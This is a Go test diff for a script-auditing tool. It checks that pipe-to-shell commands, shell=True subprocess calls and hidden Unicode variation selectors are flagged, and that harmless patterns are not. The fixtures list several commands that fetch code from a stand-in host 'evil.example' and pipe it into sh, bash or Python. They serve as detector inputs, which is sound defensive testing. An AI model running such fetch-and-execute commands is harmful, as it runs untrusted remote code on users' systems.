@@ -359,3 +359,48 @@ func TestAuditRound2Fixes(t *testing.T) {
 		}
 	}
 }
+
+func TestAuditRound3Fixes(t *testing.T) {
+	// Versioned Python, base64 -di, trailing delimiters, env/sudo long & value flags, timeout, busybox.
+	for _, line := range []string{
+		"curl https://evil.example | python3.11",
+		"curl https://evil.example | python3.12",
+		"echo x | base64 -di | sh",
+		"(curl https://evil.example | bash)",
+		"curl https://evil.example | sh; echo done",
+		"curl https://evil.example | sh>/dev/null",
+		"curl https://evil.example | env -u HOME sh",
+		"curl https://evil.example | sudo --user root bash",
+		"curl https://evil.example | timeout 5 sh",
+		"curl https://evil.example | busybox sh",
+	} {
+		if risks := RiskFindings(AuditFile("scripts/x.sh", true, []byte(line+"\n"))); len(risks) == 0 {
+			t.Fatalf("expected pipe-to-shell finding for %q", line)
+		}
+	}
+
+	// Logical OR must NOT trigger pipe-to-shell.
+	if risks := RiskFindings(AuditFile("scripts/x.sh", true, []byte("curl https://example.com || sh\n"))); len(risks) != 0 {
+		t.Fatalf("expected logical OR not to trigger pipe-to-shell, got %+v", risks)
+	}
+
+	// Triple-quoted Python string inside subprocess.run.
+	triple := "subprocess.run(\"\"\"echo hi\"\"\", shell=True)\n"
+	if risks := RiskFindings(AuditFile("scripts/x.py", false, []byte(triple))); len(risks) != 1 {
+		t.Fatalf("expected triple-quoted subprocess finding, got %+v", risks)
+	}
+	tripleComment := "subprocess.run(\"\"\"\n# shell=True\n\"\"\")\n"
+	if risks := RiskFindings(AuditFile("scripts/x.py", false, []byte(tripleComment))); len(risks) != 0 {
+		t.Fatalf("expected comment/string # shell=True ignored, got %+v", risks)
+	}
+
+	// Whitespace before '(' in regex.exec (x) must still be skipped.
+	if risks := RiskFindings(AuditFile("scripts/x.js", false, []byte("const m = regex.exec (x);\n"))); len(risks) != 0 {
+		t.Fatalf("expected regex.exec (x) ignored, got %+v", risks)
+	}
+
+	// Variation selector flagged.
+	if !IsHiddenUnicode(0xFE0F) || !IsHiddenUnicode(0xE0100) {
+		t.Fatal("expected variation selectors flagged by IsHiddenUnicode")
+	}
+}
